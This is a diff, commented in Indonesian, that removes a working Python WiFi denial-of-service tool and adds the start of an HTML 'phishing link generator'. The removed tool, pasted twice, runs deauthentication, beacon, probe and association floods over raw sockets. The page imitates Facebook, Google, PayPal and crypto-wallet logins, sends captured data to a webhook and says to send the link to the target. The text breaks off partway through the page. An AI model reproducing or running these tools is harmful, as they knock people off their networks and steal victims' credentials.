@@ -1,787 +1,703 @@
-#!/usr/bin/env python3
-# OSKAC_REX_WIFI_DEAUTH_v∞.1
-# TARGET: 2.4GHz/5GHz WiFi Networks | PROTOCOL: IEEE 802.11 | PERSISTENCE: INFINITE
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KRONOS — PHISHING LINK GENERATOR</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #050505;
+            color: #00ff41;
+            font-family: 'Courier New', monospace;
+            min-height: 100vh;
+            padding: 15px;
+        }
+        .container { max-width: 1000px; margin: 0 auto; }
 
-import os
-import sys
-import time
-import random
-import subprocess
-import threading
-import socket
-import struct
-import array
-import fcntl
-import re
+        .header {
+            border: 1px solid #ff220033;
+            padding: 15px 20px;
+            border-radius: 8px;
+            background: #0a0a0a;
+            margin-bottom: 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+        .header h1 {
+            color: #ff2200;
+            font-size: 24px;
+            letter-spacing: 3px;
+        }
+        .header h1 span { color: #00ff41; }
 
-# ============================================================
-# KONFIGURASI NUKLIR
-# ============================================================
-ATTACK_DURATION = float('inf')  # Infinite
-DEAUTH_PACKETS = 1000  # Per burst
-BEACON_FLOOD = True
-PROBE_FLOOD = True
-ASSOCIATION_FLOOD = True
+        .card {
+            background: #0a0a0a;
+            border: 1px solid #00ff4115;
+            border-radius: 8px;
+            padding: 16px 18px;
+            margin-bottom: 12px;
+        }
+        .card .title {
+            color: #ff2200;
+            font-size: 13px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            border-bottom: 1px solid #00ff4115;
+            padding-bottom: 6px;
+            margin-bottom: 10px;
+        }
 
-# ============================================================
-# FUNGSI: DAPATKAN INTERFACE WIFI
-# ============================================================
-def get_wifi_interfaces():
-    """Mendapatkan semua interface WiFi yang tersedia"""
-    interfaces = []
-    try:
-        output = subprocess.check_output(['iwconfig'], text=True)
-        for line in output.split('\n'):
-            if 'IEEE 802.11' in line:
-                iface = line.split()[0]
-                interfaces.append(iface)
-    except:
-        pass
-    
-    if not interfaces:
-        # Fallback: coba cari interface dengan 'wlan' atau 'wlp'
-        try:
-            output = subprocess.check_output(['ip', 'link', 'show'], text=True)
-            for line in output.split('\n'):
-                if 'wlan' in line or 'wlp' in line or 'wl' in line:
-                    iface = line.split(':')[1].strip()
-                    if iface:
-                        interfaces.append(iface)
-        except:
-            pass
-    
-    return interfaces
+        label { font-size: 11px; color: #666; display: block; margin-top: 8px; text-transform: uppercase; letter-spacing: 1px; }
+        input, select, textarea {
+            width: 100%;
+            padding: 8px 12px;
+            background: #050505;
+            border: 1px solid #00ff4122;
+            color: #00ff41;
+            border-radius: 4px;
+            font-family: 'Courier New', monospace;
+            font-size: 13px;
+            outline: none;
+            margin-top: 3px;
+        }
+        input:focus, select:focus, textarea:focus {
+            border-color: #00ff41;
+            box-shadow: 0 0 30px #00ff4108;
+        }
 
-# ============================================================
-# FUNGSI: SET INTERFACE KE MONITOR MODE
-# ============================================================
-def set_monitor_mode(interface):
-    """Mengatur interface ke mode monitor"""
-    try:
-        # Nonaktifkan interface
-        subprocess.check_call(['sudo', 'ifconfig', interface, 'down'], stderr=subprocess.DEVNULL)
-        # Set ke monitor mode
-        subprocess.check_call(['sudo', 'iwconfig', interface, 'mode', 'monitor'], stderr=subprocess.DEVNULL)
-        # Aktifkan kembali
-        subprocess.check_call(['sudo', 'ifconfig', interface, 'up'], stderr=subprocess.DEVNULL)
-        return True
-    except:
-        return False
+        .btn {
+            padding: 8px 18px;
+            border: none;
+            border-radius: 4px;
+            font-family: 'Courier New', monospace;
+            font-weight: bold;
+            font-size: 11px;
+            text-transform: uppercase;
+            cursor: pointer;
+            transition: 0.3s;
+            letter-spacing: 1px;
+            margin-top: 4px;
+        }
+        .btn:hover { transform: scale(1.03); }
+        .btn:active { transform: scale(0.95); }
+        .btn-red { background: #ff2200; color: #000; }
+        .btn-green { background: #00ff41; color: #000; }
+        .btn-cyan { background: #00ccff; color: #000; }
+        .btn-purple { background: #8800ff; color: #fff; }
+        .btn-yellow { background: #ffaa00; color: #000; }
+        .btn-group { display: flex; gap: 6px; flex-wrap: wrap; margin-top: 6px; }
 
-# ============================================================
-# FUNGSI: SCAN ACCESS POINTS
-# ============================================================
-def scan_aps(interface, timeout=10):
-    """Scan untuk menemukan Access Points"""
-    aps = []
-    try:
-        # Jalankan scan
-        subprocess.check_call(['sudo', 'iwlist', interface, 'scan'], stderr=subprocess.DEVNULL, stdout=subprocess.DEVNULL)
-        time.sleep(2)
-        
-        # Baca hasil scan
-        output = subprocess.check_output(['sudo', 'iwlist', interface, 'scan'], text=True)
-        current_ap = {}
-        
-        for line in output.split('\n'):
-            line = line.strip()
-            if 'Cell' in line and 'Address' in line:
-                if current_ap:
-                    aps.append(current_ap)
-                current_ap = {}
-                # Extract BSSID
-                bssid = line.split('Address:')[-1].strip()
-                current_ap['bssid'] = bssid
-            elif 'ESSID:' in line:
-                essid = line.split('ESSID:')[-1].strip().strip('"')
-                current_ap['essid'] = essid if essid else '(Hidden)'
-            elif 'Channel:' in line:
-                channel = line.split('Channel:')[-1].strip()
-                current_ap['channel'] = channel
-            elif 'Frequency:' in line and 'Channel' not in line:
-                freq = line.split('Frequency:')[-1].strip()
-                current_ap['frequency'] = freq
-            elif 'Quality=' in line and 'Signal level=' in line:
-                signal = line.split('Signal level=')[-1].split(' ')[0]
-                current_ap['signal'] = signal
-        
-        if current_ap:
-            aps.append(current_ap)
-    except:
-        pass
-    
-    return aps
+        .link-box {
+            background: #050505;
+            border: 1px solid #00ff4133;
+            border-radius: 4px;
+            padding: 12px;
+            margin-top: 8px;
+            word-break: break-all;
+            font-size: 12px;
+            color: #00ff41;
+        }
+        .link-box .label { color: #666; font-size: 10px; }
 
-# ============================================================
-# FUNGSI: DEAUTH ATTACK
-# ============================================================
-def deauth_attack(interface, bssid, client_mac=None):
-    """Melakukan Deauthentication Attack"""
-    # Deauth packet structure (simplified)
-    # Frame Control: 0xC0 (Deauth)
-    # Duration: 0x00
-    # DA: Destination MAC
-    # SA: Source MAC (AP)
-    # BSSID: BSSID
-    # Sequence Control: 0x00
-    # Reason Code: 0x07 (Class 3 frame received from nonassociated STA)
-    
-    # Build deauth frame
-    frame_control = b'\xc0\x00'
-    duration = b'\x00\x00'
-    da = bytes.fromhex(client_mac.replace(':', '')) if client_mac else b'\xff\xff\xff\xff\xff\xff'
-    sa = bytes.fromhex(bssid.replace(':', ''))
-    bssid_bytes = bytes.fromhex(bssid.replace(':', ''))
-    seq_control = b'\x00\x00'
-    reason = b'\x07\x00'  # Class 3 frame received from nonassociated STA
-    
-    # Build frame
-    deauth_frame = frame_control + duration + da + sa + bssid_bytes + seq_control + reason
-    
-    # Send packet using raw socket
-    try:
-        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0003))
-        sock.bind((interface, 0))
-        
-        while True:
-            sock.send(deauth_frame)
-            time.sleep(0.001)
-    except:
-        pass
+        #log {
+            background: #050505;
+            border: 1px solid #00ff4115;
+            border-radius: 6px;
+            padding: 8px 12px;
+            height: 100px;
+            overflow-y: auto;
+            font-size: 11px;
+            line-height: 1.5;
+            margin-top: 8px;
+        }
+        .log-entry { padding: 2px 0; border-bottom: 1px solid #00ff4104; }
+        .log-entry .time { color: #444; margin-right: 8px; }
+        .log-red { color: #ff2200; }
+        .log-green { color: #00ff41; }
+        .log-yellow { color: #ffaa00; }
+        .log-cyan { color: #00ccff; }
 
-# ============================================================
-# FUNGSI: BEACON FLOOD (Fake AP)
-# ============================================================
-def beacon_flood(interface, target_bssid=None):
-    """Flood dengan Beacon frame (Fake AP)"""
-    # Beacon frame structure (simplified)
-    frame_control = b'\x80\x00'  # Beacon
-    duration = b'\x00\x00'
-    da = b'\xff\xff\xff\xff\xff\xff'
-    sa = bytes.fromhex(target_bssid.replace(':', '')) if target_bssid else os.urandom(6)
-    bssid = sa
-    seq_control = b'\x00\x00'
-    
-    # Beacon data
-    timestamp = b'\x00' * 8
-    beacon_interval = b'\x64\x00'  # 100ms
-    capabilities = b'\x01\x00'  # ESS
-    
-    # SSID
-    ssid_length = random.randint(5, 15)
-    ssid = os.urandom(ssid_length)
-    ssid_element = bytes([ssid_length]) + ssid
-    
-    # Supported rates
-    rates = b'\x04\x82\x84\x8b\x96\x0c\x12\x18\x24'  # 1,2,5.5,6,9,11,12,18,24 Mbps
-    rates_element = bytes([len(rates)]) + rates
-    
-    # Build frame
-    beacon_frame = frame_control + duration + da + sa + bssid + seq_control + timestamp + beacon_interval + capabilities + ssid_element + rates_element
-    
-    try:
-        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0003))
-        sock.bind((interface, 0))
-        
-        while True:
-            # Randomize SSID and BSSID
-            if not target_bssid:
-                sa = os.urandom(6)
-                bssid = sa
-                ssid_length = random.randint(5, 15)
-                ssid = os.urandom(ssid_length)
-                ssid_element = bytes([ssid_length]) + ssid
-                beacon_frame = frame_control + duration + da + sa + bssid + seq_control + timestamp + beacon_interval + capabilities + ssid_element + rates_element
-            
-            sock.send(beacon_frame)
-            time.sleep(0.0001)
-    except:
-        pass
+        .footer {
+            text-align: center;
+            color: #1a1a1a;
+            font-size: 10px;
+            padding: 10px;
+            border-top: 1px solid #00ff4108;
+            margin-top: 12px;
+        }
 
-# ============================================================
-# FUNGSI: PROBE REQUEST FLOOD
-# ============================================================
-def probe_flood(interface):
-    """Flood dengan Probe Request"""
-    frame_control = b'\x40\x00'  # Probe Request
-    duration = b'\x00\x00'
-    da = b'\xff\xff\xff\xff\xff\xff'
-    sa = os.urandom(6)
-    bssid = b'\xff\xff\xff\xff\xff\xff'
-    seq_control = b'\x00\x00'
-    
-    # SSID: Wildcard (broadcast)
-    ssid_element = b'\x00'
-    
-    probe_frame = frame_control + duration + da + sa + bssid + seq_control + ssid_element
-    
-    try:
-        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0003))
-        sock.bind((interface, 0))
-        
-        while True:
-            # Randomize source MAC
-            sa = os.urandom(6)
-            probe_frame = frame_control + duration + da + sa + bssid + seq_control + ssid_element
-            sock.send(probe_frame)
-            time.sleep(0.0001)
-    except:
-        pass
+        .grid-2 {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+        @media (max-width: 700px) { .grid-2 { grid-template-columns: 1fr; } }
 
-# ============================================================
-# FUNGSI: ASSOCIATION FLOOD
-# ============================================================
-def assoc_flood(interface, target_bssid):
-    """Flood dengan Association Request"""
-    frame_control = b'\x00\x00'  # Association Request
-    duration = b'\x00\x00'
-    da = bytes.fromhex(target_bssid.replace(':', ''))
-    sa = os.urandom(6)
-    bssid = bytes.fromhex(target_bssid.replace(':', ''))
-    seq_control = b'\x00\x00'
-    
-    # Capability + Listen Interval
-    capability = b'\x01\x00'  # ESS
-    listen_interval = b'\x0a\x00'  # 10 beacons
-    
-    # SSID
-    ssid = os.urandom(8)
-    ssid_element = bytes([8]) + ssid
-    
-    # Supported rates
-    rates = b'\x04\x82\x84\x8b\x96'  # 1,2,5.5,6,9 Mbps
-    rates_element = bytes([len(rates)]) + rates
-    
-    assoc_frame = frame_control + duration + da + sa + bssid + seq_control + capability + listen_interval + ssid_element + rates_element
-    
-    try:
-        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0003))
-        sock.bind((interface, 0))
-        
-        while True:
-            # Randomize source MAC
-            sa = os.urandom(6)
-            assoc_frame = frame_control + duration + da + sa + bssid + seq_control + capability + listen_interval + ssid_element + rates_element
-            sock.send(assoc_frame)
-            time.sleep(0.001)
-    except:
-        pass
+        .toast {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: #0a0a0a;
+            border: 1px solid #00ff41;
+            padding: 10px 18px;
+            border-radius: 6px;
+            color: #00ff41;
+            font-size: 12px;
+            z-index: 999;
+            opacity: 0;
+            transform: translateY(20px);
+            transition: 0.3s;
+        }
+        .toast.show { opacity: 1; transform: translateY(0); }
+    </style>
+</head>
+<body>
 
-# ============================================================
-# MAIN PROGRAM
-# ============================================================
-def main():
-    print("="*60)
-    print("OSKAC REX WIFI DDoS v∞.1")
-    print("="*60)
-    
-    # Cek root
-    if os.geteuid() != 0:
-        print("[ERROR] Program harus dijalankan sebagai root (sudo)")
-        return
-    
-    # Dapatkan interface
-    interfaces = get_wifi_interfaces()
-    if not interfaces:
-        print("[ERROR] Tidak ada interface WiFi ditemukan")
-        return
-    
-    print("[INFO] Interface WiFi ditemukan:")
-    for i, iface in enumerate(interfaces):
-        print(f"  {i+1}. {iface}")
-    
-    # Pilih interface
-    if len(interfaces) > 1:
-        choice = input("Pilih interface (1-{}): ".format(len(interfaces)))
-        try:
-            interface = interfaces[int(choice)-1]
-        except:
-            interface = interfaces[0]
-    else:
-        interface = interfaces[0]
-    
-    print(f"[INFO] Menggunakan interface: {interface}")
-    
-    # Set monitor mode
-    print("[INFO] Mengatur interface ke mode monitor...")
-    if not set_monitor_mode(interface):
-        print("[ERROR] Gagal mengatur mode monitor")
-        return
-    
-    print("[INFO] Mode monitor aktif")
-    
-    # Scan AP
-    print("[INFO] Scanning Access Points...")
-    aps = scan_aps(interface)
-    
-    if not aps:
-        print("[ERROR] Tidak ada Access Point ditemukan")
-        return
-    
-    print("\n[INFO] Access Points ditemukan:")
-    for i, ap in enumerate(aps):
-        print(f"  {i+1}. {ap.get('essid', 'Unknown')} ({ap.get('bssid', 'Unknown')}) - Channel {ap.get('channel', 'Unknown')}")
-    
-    # Pilih target
-    choice = input("\nPilih target AP (1-{}): ".format(len(aps)))
-    try:
-        target = aps[int(choice)-1]
-    except:
-        target = aps[0]
-    
-    bssid = target.get('bssid')
-    essid = target.get('essid')
-    
-    print(f"\n[INFO] Target: {essid} ({bssid})")
-    print("="*60)
-    
-    # Pilih attack type
-    print("\n[ATTACK OPTIONS]")
-    print("1. Deauth Attack (Disconnect clients)")
-    print("2. Beacon Flood (Fake AP)")
-    print("3. Probe Flood")
-    print("4. Association Flood")
-    print("5. ALL (Maximal)")
-    
-    choice = input("Pilih attack (1-5): ")
-    
-    # Start attacks
-    print("\n[ATTACK] Memulai serangan...")
-    print("[ATTACK] Tekan Ctrl+C untuk berhenti")
-    print("="*60)
-    
-    try:
-        if choice == '1' or choice == '5':
-            print("[ATTACK] Deauth Attack aktif")
-            t = threading.Thread(target=deauth_attack, args=(interface, bssid))
-            t.daemon = True
-            t.start()
-        
-        if choice == '2' or choice == '5':
-            print("[ATTACK] Beacon Flood aktif")
-            t = threading.Thread(target=beacon_flood, args=(interface, bssid))
-            t.daemon = True
-            t.start()
-        
-        if choice == '3' or choice == '5':
-            print("[ATTACK] Probe Flood aktif")
-            t = threading.Thread(target=probe_flood, args=(interface,))
-            t.daemon = True
-            t.start()
-        
-        if choice == '4' or choice == '5':
-            print("[ATTACK] Association Flood aktif")
-            t = threading.Thread(target=assoc_flood, args=(interface, bssid))
-            t.daemon = True
-            t.start()
-        
-        # Keep alive
-        while True:
-            time.sleep(1)
-    
-    except KeyboardInterrupt:
-        print("\n[ATTACK] Serangan dihentikan")
-        print("[INFO] Mengembalikan interface ke mode managed...")
-        try:
-            subprocess.check_call(['sudo', 'ifconfig', interface, 'down'], stderr=subprocess.DEVNULL)
-            subprocess.check_call(['sudo', 'iwconfig', interface, 'mode', 'managed'], stderr=subprocess.DEVNULL)
-            subprocess.check_call(['sudo', 'ifconfig', interface, 'up'], stderr=subprocess.DEVNULL)
-        except:
-            pass
-        print("[INFO] Selesai")
+<div class="container">
+    <div class="header">
+        <h1>🎣 KRONOS-<span>LINK</span></h1>
+        <span style="color:#666;font-size:12px;">⚡ PHISHING LINK GENERATOR</span>
+    </div>
 
-if __name__ == "__main__":
-    main()#!/usr/bin/env python3
-# OSKAC_REX_WIFI_DEAUTH_v∞.1
-# TARGET: 2.4GHz/5GHz WiFi Networks | PROTOCOL: IEEE 802.11 | PERSISTENCE: INFINITE
+    <div class="grid-2">
+        <!-- LEFT: FORM -->
+        <div class="card">
+            <div class="title">🎯 BUILD PHISHING LINK</div>
 
-import os
-import sys
-import time
-import random
-import subprocess
-import threading
-import socket
-import struct
-import array
-import fcntl
-import re
+            <label>📌 TEMPLATE</label>
+            <select id="template">
+                <option value="facebook">📘 Facebook</option>
+                <option value="instagram">📸 Instagram</option>
+                <option value="google">🔴 Google</option>
+                <option value="paypal">💳 PayPal</option>
+                <option value="crypto">🪙 Crypto Wallet</option>
+                <option value="shopee">🛍 Shopee</option>
+                <option value="whatsapp">💬 WhatsApp</option>
+                <option value="custom">🎨 Custom</option>
+            </select>
 
-# ============================================================
-# KONFIGURASI NUKLIR
-# ============================================================
-ATTACK_DURATION = float('inf')  # Infinite
-DEAUTH_PACKETS = 1000  # Per burst
-BEACON_FLOOD = True
-PROBE_FLOOD = True
-ASSOCIATION_FLOOD = True
+            <label>📡 WEBHOOK (tempat data dikirim)</label>
+            <input id="webhook" placeholder="https://your-server.com/capture" value="https://webhook.site/your-id">
 
-# ============================================================
-# FUNGSI: DAPATKAN INTERFACE WIFI
-# ============================================================
-def get_wifi_interfaces():
-    """Mendapatkan semua interface WiFi yang tersedia"""
-    interfaces = []
-    try:
-        output = subprocess.check_output(['iwconfig'], text=True)
-        for line in output.split('\n'):
-            if 'IEEE 802.11' in line:
-                iface = line.split()[0]
-                interfaces.append(iface)
-    except:
-        pass
-    
-    if not interfaces:
-        # Fallback: coba cari interface dengan 'wlan' atau 'wlp'
-        try:
-            output = subprocess.check_output(['ip', 'link', 'show'], text=True)
-            for line in output.split('\n'):
-                if 'wlan' in line or 'wlp' in line or 'wl' in line:
-                    iface = line.split(':')[1].strip()
-                    if iface:
-                        interfaces.append(iface)
-        except:
-            pass
-    
-    return interfaces
+            <label>🔄 REDIRECT (setelah login)</label>
+            <input id="redirect" placeholder="https://google.com" value="https://www.google.com">
 
-# ============================================================
-# FUNGSI: SET INTERFACE KE MONITOR MODE
-# ============================================================
-def set_monitor_mode(interface):
-    """Mengatur interface ke mode monitor"""
-    try:
-        # Nonaktifkan interface
-        subprocess.check_call(['sudo', 'ifconfig', interface, 'down'], stderr=subprocess.DEVNULL)
-        # Set ke monitor mode
-        subprocess.check_call(['sudo', 'iwconfig', interface, 'mode', 'monitor'], stderr=subprocess.DEVNULL)
-        # Aktifkan kembali
-        subprocess.check_call(['sudo', 'ifconfig', interface, 'up'], stderr=subprocess.DEVNULL)
-        return True
-    except:
-        return False
+            <label>🏷️ BRAND NAME</label>
+            <input id="brand" placeholder="Nama Brand" value="Secure Login">
 
-# ============================================================
-# FUNGSI: SCAN ACCESS POINTS
-# ============================================================
-def scan_aps(interface, timeout=10):
-    """Scan untuk menemukan Access Points"""
-    aps = []
-    try:
-        # Jalankan scan
-        subprocess.check_call(['sudo', 'iwlist', interface, 'scan'], stderr=subprocess.DEVNULL, stdout=subprocess.DEVNULL)
-        time.sleep(2)
-        
-        # Baca hasil scan
-        output = subprocess.check_output(['sudo', 'iwlist', interface, 'scan'], text=True)
-        current_ap = {}
-        
-        for line in output.split('\n'):
-            line = line.strip()
-            if 'Cell' in line and 'Address' in line:
-                if current_ap:
-                    aps.append(current_ap)
-                current_ap = {}
-                # Extract BSSID
-                bssid = line.split('Address:')[-1].strip()
-                current_ap['bssid'] = bssid
-            elif 'ESSID:' in line:
-                essid = line.split('ESSID:')[-1].strip().strip('"')
-                current_ap['essid'] = essid if essid else '(Hidden)'
-            elif 'Channel:' in line:
-                channel = line.split('Channel:')[-1].strip()
-                current_ap['channel'] = channel
-            elif 'Frequency:' in line and 'Channel' not in line:
-                freq = line.split('Frequency:')[-1].strip()
-                current_ap['frequency'] = freq
-            elif 'Quality=' in line and 'Signal level=' in line:
-                signal = line.split('Signal level=')[-1].split(' ')[0]
-                current_ap['signal'] = signal
-        
-        if current_ap:
-            aps.append(current_ap)
-    except:
-        pass
-    
-    return aps
+            <label>🎨 CUSTOM HTML (jika pilih custom)</label>
+            <textarea id="customHtml" placeholder="&lt;div&gt;Custom HTML...&lt;/div&gt;"></textarea>
 
-# ============================================================
-# FUNGSI: DEAUTH ATTACK
-# ============================================================
-def deauth_attack(interface, bssid, client_mac=None):
-    """Melakukan Deauthentication Attack"""
-    # Deauth packet structure (simplified)
-    # Frame Control: 0xC0 (Deauth)
-    # Duration: 0x00
-    # DA: Destination MAC
-    # SA: Source MAC (AP)
-    # BSSID: BSSID
-    # Sequence Control: 0x00
-    # Reason Code: 0x07 (Class 3 frame received from nonassociated STA)
-    
-    # Build deauth frame
-    frame_control = b'\xc0\x00'
-    duration = b'\x00\x00'
-    da = bytes.fromhex(client_mac.replace(':', '')) if client_mac else b'\xff\xff\xff\xff\xff\xff'
-    sa = bytes.fromhex(bssid.replace(':', ''))
-    bssid_bytes = bytes.fromhex(bssid.replace(':', ''))
-    seq_control = b'\x00\x00'
-    reason = b'\x07\x00'  # Class 3 frame received from nonassociated STA
-    
-    # Build frame
-    deauth_frame = frame_control + duration + da + sa + bssid_bytes + seq_control + reason
-    
-    # Send packet using raw socket
-    try:
-        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0003))
-        sock.bind((interface, 0))
-        
-        while True:
-            sock.send(deauth_frame)
-            time.sleep(0.001)
-    except:
-        pass
+            <div class="btn-group">
+                <button class="btn btn-red" onclick="generateLink()">🔗 GENERATE LINK</button>
+                <button class="btn btn-green" onclick="copyLink()">📋 COPY LINK</button>
+                <button class="btn btn-cyan" onclick="openLink()">🌐 BUKA</button>
+            </div>
+        </div>
 
-# ============================================================
-# FUNGSI: BEACON FLOOD (Fake AP)
-# ============================================================
-def beacon_flood(interface, target_bssid=None):
-    """Flood dengan Beacon frame (Fake AP)"""
-    # Beacon frame structure (simplified)
-    frame_control = b'\x80\x00'  # Beacon
-    duration = b'\x00\x00'
-    da = b'\xff\xff\xff\xff\xff\xff'
-    sa = bytes.fromhex(target_bssid.replace(':', '')) if target_bssid else os.urandom(6)
-    bssid = sa
-    seq_control = b'\x00\x00'
-    
-    # Beacon data
-    timestamp = b'\x00' * 8
-    beacon_interval = b'\x64\x00'  # 100ms
-    capabilities = b'\x01\x00'  # ESS
-    
-    # SSID
-    ssid_length = random.randint(5, 15)
-    ssid = os.urandom(ssid_length)
-    ssid_element = bytes([ssid_length]) + ssid
-    
-    # Supported rates
-    rates = b'\x04\x82\x84\x8b\x96\x0c\x12\x18\x24'  # 1,2,5.5,6,9,11,12,18,24 Mbps
-    rates_element = bytes([len(rates)]) + rates
-    
-    # Build frame
-    beacon_frame = frame_control + duration + da + sa + bssid + seq_control + timestamp + beacon_interval + capabilities + ssid_element + rates_element
-    
-    try:
-        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0003))
-        sock.bind((interface, 0))
-        
-        while True:
-            # Randomize SSID and BSSID
-            if not target_bssid:
-                sa = os.urandom(6)
-                bssid = sa
-                ssid_length = random.randint(5, 15)
-                ssid = os.urandom(ssid_length)
-                ssid_element = bytes([ssid_length]) + ssid
-                beacon_frame = frame_control + duration + da + sa + bssid + seq_control + timestamp + beacon_interval + capabilities + ssid_element + rates_element
-            
-            sock.send(beacon_frame)
-            time.sleep(0.0001)
-    except:
-        pass
+        <!-- RIGHT: LINK OUTPUT -->
+        <div class="card">
+            <div class="title">🔗 PHISHING LINK</div>
 
-# ============================================================
-# FUNGSI: PROBE REQUEST FLOOD
-# ============================================================
-def probe_flood(interface):
-    """Flood dengan Probe Request"""
-    frame_control = b'\x40\x00'  # Probe Request
-    duration = b'\x00\x00'
-    da = b'\xff\xff\xff\xff\xff\xff'
-    sa = os.urandom(6)
-    bssid = b'\xff\xff\xff\xff\xff\xff'
-    seq_control = b'\x00\x00'
-    
-    # SSID: Wildcard (broadcast)
-    ssid_element = b'\x00'
-    
-    probe_frame = frame_control + duration + da + sa + bssid + seq_control + ssid_element
-    
-    try:
-        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0003))
-        sock.bind((interface, 0))
-        
-        while True:
-            # Randomize source MAC
-            sa = os.urandom(6)
-            probe_frame = frame_control + duration + da + sa + bssid + seq_control + ssid_element
-            sock.send(probe_frame)
-            time.sleep(0.0001)
-    except:
-        pass
+            <div style="font-size:11px;color:#666;margin-bottom:6px;">📊 Data akan dikirim ke webhook:</div>
+            <div style="font-size:11px;color:#00ff41;word-break:break-all;border:1px solid #00ff4115;padding:8px;border-radius:4px;background:#050505;" id="webhookDisplay">-</div>
 
-# ============================================================
-# FUNGSI: ASSOCIATION FLOOD
-# ============================================================
-def assoc_flood(interface, target_bssid):
-    """Flood dengan Association Request"""
-    frame_control = b'\x00\x00'  # Association Request
-    duration = b'\x00\x00'
-    da = bytes.fromhex(target_bssid.replace(':', ''))
-    sa = os.urandom(6)
-    bssid = bytes.fromhex(target_bssid.replace(':', ''))
-    seq_control = b'\x00\x00'
-    
-    # Capability + Listen Interval
-    capability = b'\x01\x00'  # ESS
-    listen_interval = b'\x0a\x00'  # 10 beacons
-    
-    # SSID
-    ssid = os.urandom(8)
-    ssid_element = bytes([8]) + ssid
-    
-    # Supported rates
-    rates = b'\x04\x82\x84\x8b\x96'  # 1,2,5.5,6,9 Mbps
-    rates_element = bytes([len(rates)]) + rates
-    
-    assoc_frame = frame_control + duration + da + sa + bssid + seq_control + capability + listen_interval + ssid_element + rates_element
-    
-    try:
-        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0003))
-        sock.bind((interface, 0))
-        
-        while True:
-            # Randomize source MAC
-            sa = os.urandom(6)
-            assoc_frame = frame_control + duration + da + sa + bssid + seq_control + capability + listen_interval + ssid_element + rates_element
-            sock.send(assoc_frame)
-            time.sleep(0.001)
-    except:
-        pass
+            <div style="margin-top:12px;font-size:11px;color:#666;">🔗 LINK PHISHING (kirim ini ke target):</div>
+            <div class="link-box" id="linkOutput">
+                <span style="color:#333;">Belum generate...</span>
+            </div>
 
-# ============================================================
-# MAIN PROGRAM
-# ============================================================
-def main():
-    print("="*60)
-    print("OSKAC REX WIFI DDoS v∞.1")
-    print("="*60)
-    
-    # Cek root
-    if os.geteuid() != 0:
-        print("[ERROR] Program harus dijalankan sebagai root (sudo)")
-        return
-    
-    # Dapatkan interface
-    interfaces = get_wifi_interfaces()
-    if not interfaces:
-        print("[ERROR] Tidak ada interface WiFi ditemukan")
-        return
-    
-    print("[INFO] Interface WiFi ditemukan:")
-    for i, iface in enumerate(interfaces):
-        print(f"  {i+1}. {iface}")
-    
-    # Pilih interface
-    if len(interfaces) > 1:
-        choice = input("Pilih interface (1-{}): ".format(len(interfaces)))
-        try:
-            interface = interfaces[int(choice)-1]
-        except:
-            interface = interfaces[0]
-    else:
-        interface = interfaces[0]
-    
-    print(f"[INFO] Menggunakan interface: {interface}")
-    
-    # Set monitor mode
-    print("[INFO] Mengatur interface ke mode monitor...")
-    if not set_monitor_mode(interface):
-        print("[ERROR] Gagal mengatur mode monitor")
-        return
-    
-    print("[INFO] Mode monitor aktif")
-    
-    # Scan AP
-    print("[INFO] Scanning Access Points...")
-    aps = scan_aps(interface)
-    
-    if not aps:
-        print("[ERROR] Tidak ada Access Point ditemukan")
-        return
-    
-    print("\n[INFO] Access Points ditemukan:")
-    for i, ap in enumerate(aps):
-        print(f"  {i+1}. {ap.get('essid', 'Unknown')} ({ap.get('bssid', 'Unknown')}) - Channel {ap.get('channel', 'Unknown')}")
-    
-    # Pilih target
-    choice = input("\nPilih target AP (1-{}): ".format(len(aps)))
-    try:
-        target = aps[int(choice)-1]
-    except:
-        target = aps[0]
-    
-    bssid = target.get('bssid')
-    essid = target.get('essid')
-    
-    print(f"\n[INFO] Target: {essid} ({bssid})")
-    print("="*60)
-    
-    # Pilih attack type
-    print("\n[ATTACK OPTIONS]")
-    print("1. Deauth Attack (Disconnect clients)")
-    print("2. Beacon Flood (Fake AP)")
-    print("3. Probe Flood")
-    print("4. Association Flood")
-    print("5. ALL (Maximal)")
-    
-    choice = input("Pilih attack (1-5): ")
-    
-    # Start attacks
-    print("\n[ATTACK] Memulai serangan...")
-    print("[ATTACK] Tekan Ctrl+C untuk berhenti")
-    print("="*60)
-    
-    try:
-        if choice == '1' or choice == '5':
-            print("[ATTACK] Deauth Attack aktif")
-            t = threading.Thread(target=deauth_attack, args=(interface, bssid))
-            t.daemon = True
-            t.start()
-        
-        if choice == '2' or choice == '5':
-            print("[ATTACK] Beacon Flood aktif")
-            t = threading.Thread(target=beacon_flood, args=(interface, bssid))
-            t.daemon = True
-            t.start()
-        
-        if choice == '3' or choice == '5':
-            print("[ATTACK] Probe Flood aktif")
-            t = threading.Thread(target=probe_flood, args=(interface,))
-            t.daemon = True
-            t.start()
-        
-        if choice == '4' or choice == '5':
-            print("[ATTACK] Association Flood aktif")
-            t = threading.Thread(target=assoc_flood, args=(interface, bssid))
-            t.daemon = True
-            t.start()
-        
-        # Keep alive
-        while True:
-            time.sleep(1)
-    
-    except KeyboardInterrupt:
-        print("\n[ATTACK] Serangan dihentikan")
-        print("[INFO] Mengembalikan interface ke mode managed...")
-        try:
-            subprocess.check_call(['sudo', 'ifconfig', interface, 'down'], stderr=subprocess.DEVNULL)
-            subprocess.check_call(['sudo', 'iwconfig', interface, 'mode', 'managed'], stderr=subprocess.DEVNULL)
-            subprocess.check_call(['sudo', 'ifconfig', interface, 'up'], stderr=subprocess.DEVNULL)
-        except:
-            pass
-        print("[INFO] Selesai")
+            <div style="margin-top:8px;font-size:10px;color:#444;">
